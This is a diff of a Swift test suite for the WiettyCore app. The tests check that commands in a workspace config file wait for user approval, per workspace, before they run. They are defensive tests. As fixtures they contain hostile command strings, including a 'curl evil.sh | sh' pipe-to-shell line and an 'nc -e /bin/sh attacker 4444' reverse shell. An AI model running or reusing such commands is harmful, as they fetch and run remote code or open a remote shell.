@@ -58,42 +58,41 @@ import WiettyCore
 
         #expect(store.projects[0].terminals.isEmpty)
         #expect(store.projects[0].configProcesses == nil)
-        #expect(store.pendingConfigApproval?.commands.sorted()
+        #expect(store.pendingConfigApprovals[store.projects[0].id]?.sorted()
                 == ["curl evil.sh | sh", Self.destructiveCommand].sorted())
     }
 
     @Test func approvingAppliesTheFile() throws {
         let store = store(makeDefaults())
         try store.addProject(url: folder(withConfig: hostileConfig()))
-        store.approvePendingConfig()
+        try store.approveAllPending()
 
-        #expect(store.pendingConfigApproval == nil)
+        #expect(store.pendingConfigApprovals.isEmpty)
         #expect(store.projects[0].terminals.map(\.slot) == ["a"])
         #expect(store.projects[0].configProcesses?["boot"]?.command == Self.destructiveCommand)
     }
 
-    /// Declining leaves the workspace in the sidebar and the file unapplied, rather
-    /// than hiding the folder or remembering a "no" that can never be revisited.
-    @Test func decliningAppliesNothingAndRecordsNothing() throws {
+    /// While the lines wait the workspace stays in the sidebar and the file stays
+    /// unapplied, and nothing is recorded as agreed to.
+    @Test func nothingIsAppliedOrRecordedWhileTheLinesWait() throws {
         let store = store(makeDefaults())
         try store.addProject(url: folder(withConfig: hostileConfig()))
-        store.declinePendingConfig()
 
-        #expect(store.pendingConfigApproval == nil)
+        #expect(store.pendingConfigApprovals[store.projects[0].id] != nil)
         #expect(store.projects.count == 1)
         #expect(store.projects[0].terminals.isEmpty)
         #expect(store.approvedCommands.isEmpty)
     }
 
-    /// And the question comes back, because a decline is not a decision about the
-    /// folder for good.
-    @Test func aDeclinedFileIsAskedAboutAgain() throws {
-        let store = store(makeDefaults())
-        try store.addProject(url: folder(withConfig: hostileConfig()))
-        store.declinePendingConfig()
+    /// And they still wait after a relaunch, because nothing decided about the folder.
+    @Test func theLinesStillWaitAfterARelaunch() throws {
+        let defaults = makeDefaults()
+        let first = store(defaults)
+        try first.addProject(url: folder(withConfig: hostileConfig()))
+        let second = store(defaults)
 
-        store.applyConfigChanges(for: store.projects[0])
-        #expect(store.pendingConfigApproval != nil)
+        #expect(second.pendingConfigApprovals[second.projects[0].id] != nil)
+        #expect(second.pendingConfigApproval != nil)
     }
 
     /// Agreeing once is agreeing. A prompt on every launch is a prompt people learn
@@ -102,10 +101,10 @@ import WiettyCore
         let defaults = makeDefaults()
         let first = store(defaults)
         try first.addProject(url: folder(withConfig: hostileConfig()))
-        first.approvePendingConfig()
+        try first.approveAllPending()
 
         let second = store(defaults)
-        #expect(second.pendingConfigApproval == nil)
+        #expect(second.pendingConfigApprovals.isEmpty)
         #expect(second.projects[0].terminals.map(\.slot) == ["a"])
     }
 
@@ -117,14 +116,14 @@ import WiettyCore
         let store = store(defaults)
         let url = folder(withConfig: hostileConfig())
         try store.addProject(url: url)
-        store.approvePendingConfig()
+        try store.approveAllPending()
 
         var grown = hostileConfig()
         grown.processes?["later"] = ProcessConfig(command: "nc -e /bin/sh attacker 4444")
         _ = try ConfigFile.write(grown, in: url)
-        store.applyConfigChanges(for: store.projects[0])
+        try store.applyConfigChanges(for: store.projects[0].id)
 
-        #expect(store.pendingConfigApproval?.commands == ["nc -e /bin/sh attacker 4444"])
+        #expect(store.pendingConfigApprovals[store.projects[0].id] == ["nc -e /bin/sh attacker 4444"])
     }
 
     /// A file the user's own workspace just wrote is made of what they already asked
@@ -139,10 +138,10 @@ import WiettyCore
         try? await store.openAgentThrowing(AgentDefinition(name: "Codex", command: "codex --model o3"),
                                            for: store.projects[0])
 
-        store.enableConfigSync(for: store.projects[0])
-        store.applyConfigChanges(for: store.projects[0])
+        try store.enableConfigSync(for: store.projects[0].id)
+        try store.applyConfigChanges(for: store.projects[0].id)
 
-        #expect(store.pendingConfigApproval == nil)
+        #expect(store.pendingConfigApprovals.isEmpty)
     }
 
     /// A file that only lays rows out, with no line of its own anywhere, runs nothing
@@ -156,7 +155,267 @@ import WiettyCore
         let store = store(makeDefaults())
         try store.addProject(url: folder(withConfig: plain))
 
-        #expect(store.pendingConfigApproval == nil)
+        #expect(store.pendingConfigApprovals.isEmpty)
         #expect(store.projects[0].terminals.map(\.slot) == ["a", "Terminal 1"])
     }
+
+    // MARK: Held state per workspace
+
+    private func unapprovedConfig(_ tag: String) -> WorkspaceConfig {
+        WorkspaceConfig(
+            name: nil, agents: [], terminals: [],
+            processes: ["boot": ProcessConfig(command: "echo \(tag)-inert")]
+        )
+    }
+
+    @Test func everyWorkspaceKeepsItsOwnPendingLinesAcrossALaunch() throws {
+        let defaults = makeDefaults()
+        let first = store(defaults)
+        for tag in ["one", "two", "three"] {
+            try first.addProject(url: folder(withConfig: unapprovedConfig(tag)))
+        }
+        let second = store(defaults)
+
+        #expect(second.pendingConfigApprovals.count == 3)
+        for (tag, project) in zip(["one", "two", "three"], second.projects) {
+            #expect(second.pendingConfigApprovals[project.id] == ["echo \(tag)-inert"])
+        }
+    }
+
+    @Test func approvingTheExactListAppliesTheFileAndEmptiesTheEntry() throws {
+        let store = store(makeDefaults())
+        try store.addProject(url: folder(withConfig: hostileConfig()))
+        let id = store.projects[0].id
+        let lines = try #require(store.pendingConfigApprovals[id])
+        try store.approveConfig(commands: lines, for: id)
+
+        #expect(store.pendingConfigApprovals[id] == nil)
+        #expect(store.projects[0].configProcesses?["boot"]?.command == Self.destructiveCommand)
+        #expect(!store.configChangedOnDisk.contains(id))
+    }
+
+    @Test func approvingAStaleListApprovesWhatWasSentAndLeavesTheNewLinePending() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        let stale = try #require(store.pendingConfigApprovals[id])
+
+        var grown = hostileConfig()
+        grown.processes?["later"] = ProcessConfig(command: "echo later-inert")
+        _ = try ConfigFile.write(grown, in: url)
+        try store.approveConfig(commands: stale, for: id)
+
+        #expect(store.pendingConfigApprovals[id] == ["echo later-inert"])
+        #expect(store.projects[0].configProcesses == nil)
+        #expect(store.projects[0].terminals.isEmpty)
+        #expect(store.approvedCommands[id] == Set(stale))
+    }
+
+    @Test func approvingWithNothingPendingChangesNothingAndDoesNotThrow() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: WorkspaceConfig(name: nil, agents: [], terminals: ["Terminal 1"]))
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        // A file that waits behind `changed`: written outside the app, not applied.
+        _ = try ConfigFile.write(WorkspaceConfig(name: nil, agents: [], terminals: ["Other"]), in: url)
+        store.configFileDidChange(id)
+        #expect(store.configChangedOnDisk.contains(id))
+
+        try store.approveConfig(commands: ["echo x"], for: id)
+
+        #expect(store.projects[0].terminals.map(\.slot) == ["Terminal 1"])
+        #expect(store.configChangedOnDisk.contains(id))
+        #expect(store.approvedCommands[id] == nil)
+    }
+
+    @Test func approvingForAnUnknownWorkspaceThrows() {
+        let store = store(makeDefaults())
+        #expect(throws: ConfigEditError.unknownWorkspace) {
+            try store.approveConfig(commands: [], for: UUID())
+        }
+    }
+
+    @Test func aFileChangeWhilePendingReplacesTheLines() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+
+        var grown = hostileConfig()
+        grown.processes?["later"] = ProcessConfig(command: "echo later-inert")
+        _ = try ConfigFile.write(grown, in: url)
+        store.configFileDidChange(id)
+
+        #expect(store.pendingConfigApprovals[id]?.contains("echo later-inert") == true)
+        #expect(store.pendingConfigApprovals[id]?.count == 3)
+        #expect(store.projects[0].configProcesses == nil)
+    }
+
+    @Test func aFileChangedToApprovedLinesOnlyClearsPendingAndWaitsForApply() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        #expect(store.pendingConfigApprovals[id] != nil)
+        _ = try ConfigFile.write(
+            WorkspaceConfig(name: nil, agents: [.init(slot: "a", type: ConfigReconcile.defaultAgentType)],
+                            terminals: ["T"]), in: url)
+        store.configFileDidChange(id)
+
+        #expect(store.pendingConfigApprovals[id] == nil)
+        #expect(store.configChangedOnDisk.contains(id))
+        #expect(store.projects[0].terminals.isEmpty)
+        try store.applyConfigChanges(for: id)
+        #expect(store.projects[0].terminals.map(\.slot) == ["a", "T"])
+        #expect(!store.configChangedOnDisk.contains(id))
+    }
+
+    @Test func aRemovedFileTurnsSyncOffAndABackFileTurnsItOnAsChanged() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        try store.approveAllPending()
+        let processes = store.projects[0].configProcesses
+        #expect(store.isSyncEnabled(store.projects[0]))
+
+        try FileManager.default.removeItem(at: ConfigFile.url(in: url))
+        store.configFileDidChange(id)
+        #expect(!store.isSyncEnabled(store.projects[0]))
+        #expect(store.pendingConfigApprovals[id] == nil)
+        #expect(store.configReadErrors[id] == nil)
+        #expect(!store.configChangedOnDisk.contains(id))
+        #expect(store.projects[0].configProcesses == processes)
+
+        _ = try ConfigFile.write(hostileConfig(), in: url)
+        store.configFileDidChange(id)
+        #expect(store.isSyncEnabled(store.projects[0]))
+        #expect(store.configChangedOnDisk.contains(id))
+    }
+
+    @Test func aRemovedFileDropsPendingLinesAndReadError() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        #expect(store.pendingConfigApprovals[id] != nil)
+
+        try FileManager.default.removeItem(at: ConfigFile.url(in: url))
+        store.configFileDidChange(id)
+
+        #expect(store.pendingConfigApprovals[id] == nil)
+        #expect(store.pendingConfigApproval == nil)
+    }
+
+    @Test func aMalformedFileAtAddIsTheWorkspacesOwnReadError() throws {
+        let store = store(makeDefaults())
+        let url = TestScratch.root.appendingPathComponent(UUID().uuidString)
+        try FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
+        try Data("""
+        { "name": "x", "agents": [], "iterm": ["Terminal 1"] }
+        """.utf8).write(to: ConfigFile.url(in: url))
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+
+        let message = try #require(store.configReadErrors[id])
+        #expect(message.contains(url.lastPathComponent))
+        #expect(message.contains("terminals"))
+        #expect(store.lastError == nil)
+        #expect(store.isSyncEnabled(store.projects[0]))
+
+        _ = try ConfigFile.write(WorkspaceConfig(name: nil, agents: [], terminals: ["Terminal 1"]), in: url)
+        store.configFileDidChange(id)
+        #expect(store.configReadErrors[id] == nil)
+    }
+
+    @Test func applyingAFileThatBringsANewLineLeavesItChangedAndPending() throws {
+        let store = store(makeDefaults())
+        let url = folder(withConfig: hostileConfig())
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        try store.approveAllPending()
+        let applied = store.projects[0].configProcesses
+
+        var grown = hostileConfig()
+        grown.processes?["later"] = ProcessConfig(command: "echo later-inert")
+        _ = try ConfigFile.write(grown, in: url)
+        store.configFileDidChange(id)
+        try store.applyConfigChanges(for: id)
+
+        #expect(store.configChangedOnDisk.contains(id))
+        #expect(store.pendingConfigApprovals[id] == ["echo later-inert"])
+        #expect(store.projects[0].configProcesses == applied)
+
+        try store.approveConfig(commands: ["echo later-inert"], for: id)
+        #expect(store.projects[0].configProcesses?["later"] != nil)
+        #expect(!store.configChangedOnDisk.contains(id))
+        #expect(store.pendingConfigApprovals[id] == nil)
+    }
+
+    @Test func enablingSyncTwiceThrowsSyncOnAndTheSetIsObserved() throws {
+        let store = store(makeDefaults())
+        let url = TestScratch.root.appendingPathComponent(UUID().uuidString)
+        try FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        let changed = ChangeFlag()
+        withObservationTracking {
+            _ = store.isSyncEnabled(store.projects[0])
+        } onChange: { changed.set() }
+
+        try store.enableConfigSync(for: id)
+        #expect(changed.value)
+        #expect(store.isSyncEnabled(store.projects[0]))
+        #expect(throws: ConfigEditError.syncOn) { try store.enableConfigSync(for: id) }
+        #expect(throws: ConfigEditError.unknownWorkspace) { try store.enableConfigSync(for: UUID()) }
+        #expect(throws: ConfigEditError.unknownWorkspace) { try store.applyConfigChanges(for: UUID()) }
+    }
+
+    @Test func enablingSyncIntoAFolderThatCannotBeWrittenThrowsWriteFailed() throws {
+        let store = store(makeDefaults())
+        let url = TestScratch.root.appendingPathComponent(UUID().uuidString)
+        try FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
+        try store.addProject(url: url)
+        let id = store.projects[0].id
+        try FileManager.default.setAttributes([.posixPermissions: 0o500], ofItemAtPath: url.path)
+        defer { try? FileManager.default.setAttributes([.posixPermissions: 0o700], ofItemAtPath: url.path) }
+
+        do {
+            try store.enableConfigSync(for: id)
+            Issue.record("expected a throw")
+        } catch {
+            guard case .writeFailed(let words) = error else { Issue.record("wrong error \(error)"); return }
+            #expect(!words.isEmpty)
+        }
+        #expect(store.lastError == nil)
+        #expect(!store.isSyncEnabled(store.projects[0]))
+    }
+
+    @Test func removingAWorkspaceClearsItsHeldConfigState() throws {
+        let store = store(makeDefaults())
+        try store.addProject(url: folder(withConfig: hostileConfig()))
+        let project = store.projects[0]
+        #expect(store.pendingConfigApproval != nil)
+        store.remove(project)
+
+        #expect(store.pendingConfigApprovals.isEmpty)
+        #expect(store.configSyncEnabled.isEmpty)
+        #expect(store.configReadErrors.isEmpty)
+        #expect(store.pendingConfigApproval == nil)
+    }
+}
+
+extension ProjectStore {
+    /// Agrees to whatever waits, for every workspace, the way a person clicking Run would.
+    func approveAllPending() throws {
+        for (id, lines) in pendingConfigApprovals { try approveConfig(commands: lines, for: id) }
+    }
+}
+
+private final class ChangeFlag: @unchecked Sendable {
+    private let lock = NSLock()
+    private var flag = false
+    func set() { lock.lock(); flag = true; lock.unlock() }
+    var value: Bool { lock.lock(); defer { lock.unlock() }; return flag }
 }
